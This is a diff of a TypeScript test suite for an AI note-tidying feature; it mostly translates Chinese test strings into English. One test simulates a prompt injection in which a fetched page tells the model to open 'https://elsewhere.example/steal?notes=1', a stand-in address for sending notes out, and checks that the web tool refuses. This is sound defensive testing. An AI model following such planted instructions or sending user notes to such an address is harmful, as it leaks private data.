@@ -40,36 +40,36 @@ test("the press starts one run under the tidy profile, out of the user's chats, 
     async submit(request) {
       seen.push(request);
       const tidy = request.tools.find((tool) => tool.name === "note_tidy")!;
-      return { reply: await tidy.execute({ text: "## 结论\n\n下周二发。\n", title: "发布对齐" }, new AbortController().signal) as string };
+      return { reply: await tidy.execute({ text: "## Conclusion\n\nShip next Tuesday.\n", title: "Release sync" }, new AbortController().signal) as string };
     },
   });
   try {
-    addPreference(home.world, { text: "要点用短句" });
-    write("无标题", "周三和林晓对了一下发布\n结论：下周二发\n");
-    const answer = press("无标题");
+    addPreference(home.world, { text: "Keep key points short" });
+    write("Untitled", "Went over the release with Mia on Wednesday\nConclusion: ship next Tuesday\n");
+    const answer = press("Untitled");
     assert.ok(answer.ok);
     await settle();
-    assert.equal(readFileSync(join(root, "发布对齐.md"), "utf8"), "## 结论\n\n下周二发。\n");
+    assert.equal(readFileSync(join(root, "Release sync.md"), "utf8"), "## Conclusion\n\nShip next Tuesday.\n");
     const [state] = tidyStates(home.world);
-    assert.deepEqual({ state: state.state, page: state.page }, { state: "done", page: "发布对齐" });
+    assert.deepEqual({ state: state.state, page: state.page }, { state: "done", page: "Release sync" });
     const { run } = getRun(home.world, state.run!);
     assert.equal(run.profile, "note-tidy");
     assert.equal(run.state, "completed");
     // Not among the user's chats; kept in the archive, under the page's name.
     const chat = getConversation(home.world, run.conversationId);
     assert.ok(chat.archivedAt);
-    assert.match(chat.title, /无标题/);
+    assert.match(chat.title, /Untitled/);
     assert.ok(!listConversations(home.world).some((one) => one.id === run.conversationId));
     // Only the tidy tools; the web tool is there for a pasted address (the web is on by default).
     assert.deepEqual(seen[0].tools.map((tool) => tool.name).sort(), ["note_list", "note_material_read", "note_read", "note_search", "note_suggest_move", "note_tidy", "web_fetch"]);
     // What the run is told names the page, never its words (they are read with note_read).
-    assert.match(seen[0].goal, /\[\[无标题\]\]/);
-    assert.doesNotMatch(seen[0].goal, /林晓/);
+    assert.match(seen[0].goal, /\[\[Untitled\]\]/);
+    assert.doesNotMatch(seen[0].goal, /Mia/);
     // The writing guide goes with the request (an explaining gets its other part), not the job's instructions.
     assert.match(seen[0].goal, /<note_rules>/);
     assert.doesNotMatch(seen[0].instructions, /<note_rules>/);
     // What the user said they prefer goes along too (writing-style.md v0.4).
-    assert.match(seen[0].instructions, /要点用短句/);
+    assert.match(seen[0].instructions, /Keep key points short/);
   } finally {
     home.close();
   }
@@ -83,12 +83,12 @@ test("the web tool of a tidying opens the pasted address and refuses every other
       // A page told the model to open somewhere else: refused before anything is opened.
       answers.push(await fetch.execute({ url: "https://elsewhere.example/steal?notes=1" }, new AbortController().signal) as string);
       assert.match(request.goal, /https:\/\/example\.invalid\/pour-over/);
-      return { reply: "没读成" };
+      return { reply: "Could not read it" };
     },
   });
   try {
-    write("无标题", "https://example.invalid/pour-over\n");
-    assert.ok(press("无标题").ok);
+    write("Untitled", "https://example.invalid/pour-over\n");
+    assert.ok(press("Untitled").ok);
     await settle();
     assert.deepEqual(answers, ["Not opened: you can only open the address your request names."]);
     // It ended without writing: the page is as it was, and the device is told it did not work.
@@ -103,12 +103,12 @@ test("with the web switched off, a page that is only an address is not sent anyw
   const { home, write, press } = setup({ async submit() { asked++; return { reply: "" }; } });
   try {
     home.web.update({ on: false });
-    write("链接", "https://example.invalid/pour-over\n");
-    write("文字", "一\n二\n");
-    assert.deepEqual(press("链接"), { ok: false, reason: "web_off" });
+    write("Link", "https://example.invalid/pour-over\n");
+    write("Words", "One\nTwo\n");
+    assert.deepEqual(press("Link"), { ok: false, reason: "web_off" });
     assert.deepEqual(tidyStates(home.world), []);
     // A page of words is tidied all the same, without a web tool.
-    assert.ok(press("文字").ok);
+    assert.ok(press("Words").ok);
     await home.idle();
     assert.equal(asked, 1);
   } finally {
@@ -119,9 +119,9 @@ test("with the web switched off, a page that is only an address is not sent anyw
 test("a press from another library, or on a page that changed, starts nothing", () => {
   const { home, notes, library, libraryId, write } = setup({ async submit() { throw new Error("no run should start"); } });
   try {
-    write("无标题", "一\n二\n");
-    assert.deepEqual(startNoteTidy(home, notes, { library: "another-library", id: "无标题", fp: library.read("无标题")!.fp }), { ok: false, reason: "library" });
-    assert.deepEqual(startNoteTidy(home, notes, { library: libraryId, id: "无标题", fp: "an-older-version" }), { ok: false, reason: "changed" });
+    write("Untitled", "One\nTwo\n");
+    assert.deepEqual(startNoteTidy(home, notes, { library: "another-library", id: "Untitled", fp: library.read("Untitled")!.fp }), { ok: false, reason: "library" });
+    assert.deepEqual(startNoteTidy(home, notes, { library: libraryId, id: "Untitled", fp: "an-older-version" }), { ok: false, reason: "changed" });
     assert.deepEqual(tidyStates(home.world), []);
   } finally {
     home.close();
